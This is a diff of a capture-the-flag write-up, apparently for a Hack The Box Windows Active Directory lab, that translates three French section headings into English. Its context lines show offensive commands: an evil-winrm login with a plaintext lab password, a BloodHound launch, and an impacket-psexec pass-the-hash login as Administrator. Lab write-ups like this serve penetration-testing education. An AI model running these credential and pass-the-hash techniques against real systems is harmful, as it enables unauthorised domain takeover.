@@ -276,7 +276,7 @@ evil-winrm -i 10.10.10.175 -u 'fsmith' -p 'Thestrokes23'
 
 <figure><img src="../../../.gitbook/assets/image (1584).png" alt=""><figcaption></figcaption></figure>
 
-## Elevation of privilege:
+## Privilege Escalation:
 
 #### **Special Privileges Check:**
 
@@ -345,7 +345,7 @@ lsof -i:7474
 
 <img src="../../../.gitbook/assets/image (2117).png" alt="" data-size="original">
 
-#### Lancement de Bloodhound.
+#### Launching BloodHound.
 
 ```bash
 bloodhound &> /dev/null & disown
@@ -410,7 +410,7 @@ impacket-psexec EGOTISTICAL-BANK.LOCAL/Administrator@10.10.10.175 cmd.exe -hashe
 
 <figure><img src="../../../.gitbook/assets/image (1582).png" alt=""><figcaption></figcaption></figure>
 
-### Flag finale :)
+### Final Flag :)
 
 <figure><img src="../../../.gitbook/assets/image (1583).png" alt=""><figcaption></figcaption></figure>
 
